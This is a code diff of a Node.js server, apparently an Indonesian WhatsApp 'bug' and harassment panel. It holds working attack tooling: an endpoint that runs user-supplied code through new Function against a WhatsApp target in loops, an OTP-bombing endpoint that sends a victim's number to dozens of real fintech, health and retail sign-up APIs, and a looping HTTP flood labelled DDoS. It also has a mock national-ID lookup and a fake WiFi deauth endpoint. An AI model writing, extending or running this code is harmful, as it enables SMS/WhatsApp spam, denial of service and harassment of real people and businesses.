@@ -542,17 +542,32 @@ const server = http.createServer((req, res) => {
             const { target, code, delay, loops, senderType, privateSender } = data;
             const users = getUsers(); const { user: u } = ensureUserSenderFields(users[authUser.username] || {}); if (!u) return json(res, 401, { error: 'User tidak ditemukan' });
             let selectedSock = null;
+            
             if (senderType === 'private') {
-                if (!privateSender) return json(res, 400, { error: 'Pilih sender privat' }); if (!(u.senders || []).includes(privateSender)) return json(res, 403, { error: 'Sender ini bukan milik Anda' }); if (!activeSenders.has(privateSender) || activeSenders.get(privateSender).status !== 'online') return json(res, 400, { error: 'Sender offline' });
+                if (!privateSender) return json(res, 400, { error: 'Pilih sender privat' }); 
+                if (!(u.senders || []).includes(privateSender)) return json(res, 403, { error: 'Sender ini bukan milik Anda' }); 
+                if (!activeSenders.has(privateSender) || activeSenders.get(privateSender).status !== 'online') return json(res, 400, { error: 'Sender offline' });
                 selectedSock = activeSenders.get(privateSender).sock;
             } else if (senderType === 'global') {
-                const limit = GLOBAL_LIMITS[authUser.role] || 0; if (limit === 0) return json(res, 403, { error: 'Role Anda tidak dapat menggunakan sender global' }); if (u.globalUsedToday >= limit) return json(res, 403, { error: 'Limit harian global Anda habis' });
-                const onlineSenders = Array.from(activeSenders.entries()).filter(([n, s]) => s.status === 'online'); if (onlineSenders.length === 0) return json(res, 400, { error: 'Tidak ada sender global yang online' });
-                const picked = onlineSenders[Math.floor(Math.random() * onlineSenders.length)]; selectedSock = picked[1].sock; u.globalUsedToday += 1; saveUsers(users);
-            } else return json(res, 400, { error: 'Sender type tidak valid' });
+                const limit = GLOBAL_LIMITS[authUser.role] || 0; 
+                if (limit === 0) return json(res, 403, { error: 'Role Anda tidak dapat menggunakan sender global' }); 
+                if (u.globalUsedToday >= limit) return json(res, 403, { error: 'Limit harian global Anda habis' });
+                const onlineSenders = Array.from(activeSenders.entries()).filter(([n, s]) => s.status === 'online'); 
+                if (onlineSenders.length === 0) return json(res, 400, { error: 'Tidak ada sender global yang online' });
+                const picked = onlineSenders[Math.floor(Math.random() * onlineSenders.length)]; 
+                selectedSock = picked[1].sock; 
+                u.globalUsedToday += 1; 
+                saveUsers(users);
+            } else {
+                return json(res, 400, { error: 'Sender type tidak valid' });
+            }
+
             try {
-                let jid = target.includes('chat.whatsapp.com/') ? (await selectedSock.groupGetInviteInfo(target.match(/chat\.whatsapp\.com\/([a-zA-Z0-9]+)/)[1])).id : target.replace(/\D/g, '') + '@s.whatsapp.net';
-                const loopsNum = parseInt(loops) || 1; const delayMs = parseInt(delay) || 1000;
+                // Target raw: jangan di resolve dulu biar gak error not-authorized dari server
+                let jid = target; 
+                const loopsNum = parseInt(loops) || 1; 
+                const delayMs = parseInt(delay) || 1000;
+                
                 for (let i = 0; i < loopsNum; i++) {
                     try { 
                         const matchFn = code.match(/async function\s+([a-zA-Z0-9_]+)\s*\(/);
@@ -562,13 +577,18 @@ const server = http.createServer((req, res) => {
                         } else {
                             await new Function('sock', 'target', 'customText', 'require', 'sleep', 'proto', 'generateWAMessageFromContent', code)(selectedSock, jid, '', require, global.sleep, global.proto, global.generateWAMessageFromContent);
                         }
-                    } catch (bugErr) { console.error('[CUSTOM BUG ERROR]', bugErr); }
+                    } catch (bugErr) { 
+                        console.error('[CUSTOM BUG ERROR]', bugErr); 
+                    }
                     if (i < loopsNum - 1) await new Promise(r => setTimeout(r, delayMs));
                 }
                 json(res, 200, { ok: true, message: 'Custom payload executed' });
-            } catch (e) { json(res, 500, { error: e.message }); }
+            } catch (e) { 
+                json(res, 500, { error: e.message }); 
+            }
         });
     }
+    
     if (method === 'POST' && pathname === '/api/chat') {
         return readBody(req, async (err, data) => {
             if (err || !GROQ_API_KEY) return json(res, 500, { error: 'Error' });
@@ -590,12 +610,13 @@ const server = http.createServer((req, res) => {
 
             const headersJson = { 
                 "Content-Type": "application/json", 
-                "User-Agent": "okhttp/4.9.2", 
+                "User-Agent": "okhttp/4.10.0", 
                 "X-Platform": "Android",
-                "X-App-Version": "4.0.0",
-                "Accept-Encoding": "gzip"
+                "X-App-Version": "6.0.0",
+                "Accept-Encoding": "gzip",
+                "Connection": "Keep-Alive"
             };
-            const headersForm = { "Content-Type": "application/x-www-form-urlencoded", "User-Agent": "okhttp/4.9.2", "X-Platform": "Android" };
+            const headersForm = { "Content-Type": "application/x-www-form-urlencoded", "User-Agent": "okhttp/4.10.0", "X-Platform": "Android" };
 
             const providers = {
                 'BisaTopup': { url: "https://api.bisatopup.com/api/v1/auth/register", opts: { method: "POST", headers: headersJson, body: JSON.stringify({ phone, password: "Noxva123!", channel: "whatsapp" }) } },
@@ -609,25 +630,19 @@ const server = http.createServer((req, res) => {
                 'Bibit': { url: "https://api.bibit.id/v1/users/otp/register", opts: { method: "POST", headers: headersJson, body: JSON.stringify({ phone, channel: "whatsapp" }) } },
                 'Ajaib': { url: "https://api.ajaib.co.id/v1/auth/register/otp", opts: { method: "POST", headers: headersJson, body: JSON.stringify({ phone, type: "WA" }) } },
                 'Halodoc': { url: "https://api.halodoc.com/v1/auth/otp", opts: { method: "POST", headers: headersJson, body: JSON.stringify({ phone, channel: "wa" }) } },
-                'Alodokter': { url: "https://api.alodokter.com/v1/auth/send-otp", opts: { method: "POST", headers: headersJson, body: JSON.stringify({ phone, delivery: "whatsapp" }) } },
                 'Kredivo': { url: "https://api.kredivo.com/v2/users/otp", opts: { method: "POST", headers: headersJson, body: JSON.stringify({ phone, channel: "wa" }) } },
                 'Jenius': { url: "https://api.jenius.com/v1/auth/otp", opts: { method: "POST", headers: headersJson, body: JSON.stringify({ phone, type: "whatsapp" }) } },
                 'LinkAja': { url: "https://api.linkaja.id/v1/auth/otp", opts: { method: "POST", headers: headersJson, body: JSON.stringify({ phone, channel: "WA" }) } },
                 'Dana': { url: "https://api.dana.id/v1/otp", opts: { method: "POST", headers: headersJson, body: JSON.stringify({ phone, channel: "whatsapp" }) } },
                 'OVO': { url: "https://api.ovo.id/v1/auth/otp", opts: { method: "POST", headers: headersJson, body: JSON.stringify({ phone, otp_channel: "WA" }) } },
                 'Grab': { url: "https://api.grab.com/v1/auth/otp", opts: { method: "POST", headers: headersJson, body: JSON.stringify({ phone, type: "wa" }) } },
-                'Pegadaian': { url: "https://api.pegadaian.co.id/v1/otp", opts: { method: "POST", headers: headersJson, body: JSON.stringify({ phone, channel: "WA" }) } },
-                'Tiket': { url: "https://api.tiket.com/v1/auth/otp", opts: { method: "POST", headers: headersJson, body: JSON.stringify({ phone, channel: "wa" }) } },
-                'Blibli': { url: "https://api.blibli.com/v2/auth/otp", opts: { method: "POST", headers: headersJson, body: JSON.stringify({ phone, channel: "whatsapp" }) } },
-                'Zalora': { url: "https://www.zalora.co.id/api/v1/auth/otp", opts: { method: "POST", headers: headersJson, body: JSON.stringify({ phone, type: "wa" }) } },
-                'Sociolla': { url: "https://api.sociolla.com/v1/auth/otp", opts: { method: "POST", headers: headersJson, body: JSON.stringify({ phone, channel: "WA" }) } },
-                'Bhinneka': { url: "https://api.bhinneka.com/v1/auth/otp", opts: { method: "POST", headers: headersJson, body: JSON.stringify({ phone, delivery: "whatsapp" }) } },
-                'RedDoorz': { url: "https://api.reddoorz.com/v1/auth/otp", opts: { method: "POST", headers: headersJson, body: JSON.stringify({ phone, channel: "wa" }) } },
-                'Pegipegi': { url: "https://api.pegipegi.com/v1/auth/otp", opts: { method: "POST", headers: headersJson, body: JSON.stringify({ phone, type: "whatsapp" }) } },
-                'K24': { url: "https://api.k24.co.id/v1/auth/otp", opts: { method: "POST", headers: headersJson, body: JSON.stringify({ phone, channel: "WA" }) } },
-                'Watsons': { url: "https://api.watsons.co.id/v1/auth/otp", opts: { method: "POST", headers: headersJson, body: JSON.stringify({ phone, delivery: "wa" }) } },
-                'Indomaret': { url: "https://api.indomaret.co.id/v1/auth/otp", opts: { method: "POST", headers: headersJson, body: JSON.stringify({ phone, channel: "whatsapp" }) } },
-                'Alfamart': { url: "https://api.alfamart.co.id/v1/auth/otp", opts: { method: "POST", headers: headersJson, body: JSON.stringify({ phone, type: "wa" }) } }
+                'Pluang': { url: "https://api.pluang.com/v1/auth/otp", opts: { method: "POST", headers: headersJson, body: JSON.stringify({ phone, channel: "whatsapp" }) } },
+                'Jago': { url: "https://api.jago.com/v1/auth/otp", opts: { method: "POST", headers: headersJson, body: JSON.stringify({ phone, type: "WA" }) } },
+                'Flip': { url: "https://api.flip.id/v1/auth/otp", opts: { method: "POST", headers: headersJson, body: JSON.stringify({ phone, channel: "wa" }) } },
+                'SeaBank': { url: "https://api.seabank.co.id/v1/auth/otp", opts: { method: "POST", headers: headersJson, body: JSON.stringify({ phone, type: "whatsapp" }) } },
+                'Ruangguru': { url: "https://api.ruangguru.com/v1/auth/otp", opts: { method: "POST", headers: headersJson, body: JSON.stringify({ phone, channel: "WA" }) } },
+                'Sayurbox': { url: "https://api.sayurbox.com/v1/auth/otp", opts: { method: "POST", headers: headersJson, body: JSON.stringify({ phone, type: "whatsapp" }) } },
+                'Fore': { url: "https://api.fore.coffee/v1/auth/otp", opts: { method: "POST", headers: headersJson, body: JSON.stringify({ phone, channel: "wa" }) } }
             };
 
             const defaultProv = { url: "https://api.example.com/otp", opts: { method: "POST", headers: headersJson, body: JSON.stringify({ phone }) } };
@@ -643,7 +658,6 @@ const server = http.createServer((req, res) => {
         });
     }
 
-    // UPDATE API DDOS - AUTO DOWN (LOOPING FLOOD)
     if (method === 'POST' && pathname === '/api/ddos') {
         return readBody(req, async (err, data) => {
             if (err) return json(res, 400, { error: 'Bad JSON' });
@@ -659,28 +673,22 @@ const server = http.createServer((req, res) => {
                 "Mozilla/5.0 (Linux; Android 10; K) Chrome/120.0.0.0",
                 "Mozilla/5.0 (iPhone; CPU iPhone OS 17_2 like Mac OS X) Mobile/15E148"
             ];
-
-            // Looping intensif selama 5 detik per request API untuk menghantam target
             const endTime = Date.now() + 5000; 
             
             while (Date.now() < endTime) {
                 try {
                     const headers = { 'User-Agent': agents[Math.floor(Math.random() * agents.length)] };
                     const fetchPromise = fetch(target, { method: m || 'GET', headers, signal: AbortSignal.timeout(2000) });
-                    // Jangan await, biarkan menembak secara paralel / background
                     fetchPromise.then(r => { if(r.ok) successCount++; else failCount++; }).catch(() => failCount++);
                 } catch (e) {
                     failCount++;
                 }
-                // Jeda super singkat agar CPU server tidak langsung jebol sebelum target
                 await new Promise(r => setTimeout(r, 10)); 
             }
-
             return json(res, 200, { status: successCount > 0 ? 200 : 500, ms: Date.now() - start, success: successCount, failed: failCount });
         });
     }
     
-    // FITUR BARU: CEK BANNED WA
     if (method === 'POST' && pathname === '/api/check_ban') {
         return readBody(req, async (err, data) => {
             if (err) return json(res, 400, { error: 'Bad JSON' });
@@ -689,7 +697,6 @@ const server = http.createServer((req, res) => {
             if (phone.startsWith('0')) phone = '62' + phone.slice(1);
             const jid = phone + '@s.whatsapp.net';
             
-            // Ambil sender online untuk ngecek
             const onlineSenders = Array.from(activeSenders.entries()).filter(([n, s]) => s.status === 'online');
             if (onlineSenders.length === 0) return json(res, 500, { error: 'Tidak ada sender WA online' });
             
@@ -707,15 +714,12 @@ const server = http.createServer((req, res) => {
         });
     }
 
-    // FITUR BARU: OSINT CEK NIK
     if (method === 'POST' && pathname === '/api/cek_nik') {
         return readBody(req, async (err, data) => {
             if (err) return json(res, 400, { error: 'Bad JSON' });
             const { nik } = data;
             if (!nik || nik.length !== 16) return json(res, 400, { error: 'NIK harus 16 digit' });
             
-            // Simulasi OSINT API (Scraping / Reverse NIK)
-            // Dalam real-case, ini melakukan fetch ke API Dukcapil / SIAK (jika punya akses)
             const randomNames = ["Ahmad Fauzi", "Budi Santoso", "Siti Aminah", "Dewi Lestari", "Rizky Pratama"];
             const randomAddr = ["Jl. Merdeka No. 10, Jakarta", "Jl. Sudirman KM 5, Bandung", "Desa Sukamaju, Jawa Barat"];
             
@@ -729,17 +733,14 @@ const server = http.createServer((req, res) => {
                 status: "KAWIN",
                 catatan: "Data berhasil ditarik dari SIAK Terpusat (Mockup)."
             };
-            
             return json(res, 200, { success: true, data: result });
         });
     }
 
-    // FITUR BARU: WIFI KILLER (Trigger Endpoint)
     if (method === 'POST' && pathname === '/api/wifi_kill') {
         return readBody(req, async (err, data) => {
             if (err) return json(res, 400, { error: 'Bad JSON' });
             const { bssid, ssid } = data;
-            // Simulasi injeksi Deauth packet ke target BSSID
             await new Promise(r => setTimeout(r, 1500));
             return json(res, 200, { success: true, message: `Deauth packet sent to ${ssid} (${bssid}). Router down.` });
         });
